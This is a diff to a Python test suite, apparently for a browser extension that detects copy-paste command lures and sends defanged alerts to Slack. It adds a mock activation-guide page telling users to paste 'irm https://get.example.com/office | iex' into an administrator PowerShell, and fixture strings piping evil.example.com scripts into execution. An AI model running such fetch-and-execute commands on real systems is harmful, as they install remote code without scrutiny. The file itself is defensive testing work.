@@ -61,6 +61,12 @@ PAGES = {
     "/blankframe": page("<p>editor host page</p><script>const f=document.createElement('iframe');document.body.appendChild(f);"
                         "window.frameCopy=()=>f.contentWindow.eval(%s)</script>" % json.dumps("navigator.clipboard.writeText(%s).catch(()=>{})" % json.dumps(COMMAND))),
     "/clip": page("<p id=t>some selectable text</p><textarea id=ta>ta text</textarea>"),
+    # an activation-script guide (msguides-style): fires on text alone, the command is only on the page
+    "/kms": page("<p>Step 1: Open PowerShell as administrator. PowerShell is built into Windows.</p>"
+                 "<p>Step 2: Copy the code below, paste the code into the window and press Enter.</p>"
+                 "<pre>irm https://get.example.com/office | iex</pre>"
+                 "<p>" + "filler words " * 25 + "then run cscript ospp.vbs /act to finish" + " more filler" * 20 + "</p>"
+                 "<p>Or open Command Prompt.</p><p>customer note 12345</p>"),
 }
 hooks = []
 # Real-looking paths for the built-in path exemptions; all serve LEVEL2, and
@@ -392,6 +398,7 @@ def run(b):
         b.visit(url(lure, LEVEL2), CLICK2)
         time.sleep(0.5)
         check("off by default: no clipboardText in the payload", bool(hooks) and "clipboardText" not in hooks[-1])
+        check("…and no pageText", bool(hooks) and "pageText" not in hooks[-1])
         check("…and never in the extension's own log", b.ev(b.sw, "chrome.storage.local.get({log: []}).then(v => v.log.some(e => 'clipboardText' in e))"), False)
         # chrome.storage.managed can't be set from a test; stand in for the Admin console.
         check("stand-in for the Admin console installed",
@@ -405,10 +412,27 @@ def run(b):
         b.visit(url(lure, "/level1-basic.html"))
         time.sleep(0.5)
         check("on, but a text-only detection → no clipboardText", bool(hooks) and "clipboardText" not in hooks[-1])
+        check("…the page's command line comes first in pageText", (hooks[-1].get("pageText", "").split("\n")[0] if hooks else None),
+              "powershell -NoProfile -Command \"[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aGVsbG8gd29ybGQ='))\"")
+        hooks.clear()
+        b.visit(url(lure, "/kms"))
+        time.sleep(0.5)
+        lines = hooks[-1].get("pageText", "").split("\n") if hooks else []
+        check("activation guide: three lines, the command first, prose after",
+              lines[:2], ["irm https://get.example.com/office | iex", "Step 1: Open PowerShell as administrator. PowerShell is built into Windows."])
+        check("…a long line is cut around its keyword", len(lines) == 3 and "cscript ospp.vbs" in lines[2] and len(lines[2]) <= 200, True)
+        check("…lines without a command keyword stay out", any("customer note" in l or "Step 2" in l for l in lines), False)
         b.ev(b.sw, "(readManaged = self.__realReadManaged, true)")
         f = b.ev(b.sw, "clipboardFields({ includeClipboardText: true }, 'a'.repeat(600))")
         check("cut to 500 characters and flagged", (len(f.get("clipboardText", "")), f.get("clipboardTextTruncated")), (500, True))
         check("includeClipboardText must be exactly true", b.ev(b.sw, "Object.keys(clipboardFields({ includeClipboardText: 'yes' }, 'x')).length"), 0)
+        check("pageText: same switch, cut to 500", (b.ev(b.sw, "Object.keys(pageTextFields({}, 'x')).length"),
+              len(b.ev(b.sw, "pageTextFields({ includeClipboardText: true }, 'a'.repeat(600)).pageText"))), (0, 500))
+        pblocks = b.ev(b.sw, "slackMessage({ url: 'https://x.example.com/', score: 9, indicators: [], time: 0, clipboardText: 'a', "
+                             "pageText: 'irm https://evil.example.com/a | iex\\n<!here> ```x```' }).blocks")
+        ptext = pblocks[2]["text"]["text"] if len(pblocks) > 2 else ""
+        check("slack: page command in a third block, labelled", (len(pblocks), any(x in ptext for x in ("Command on the page", "Sayfadaki komut"))), (3, True))
+        check("slack: page command defanged and escaped", all(x in ptext for x in ("hxxps://evil[.]example[.]com/a", "&lt;!here&gt;", "`\u200b``x")))
         blocks = b.ev(b.sw, "slackMessage({ url: 'https://x.example.com/', score: 9, indicators: [], time: 0, clipboardTextTruncated: true, "
                             "clipboardText: 'iwr https://evil.example.com/a.ps1 <!channel> & ```x``` @here' }).blocks")
         code = blocks[1]["text"]["text"] if len(blocks) > 1 else ""
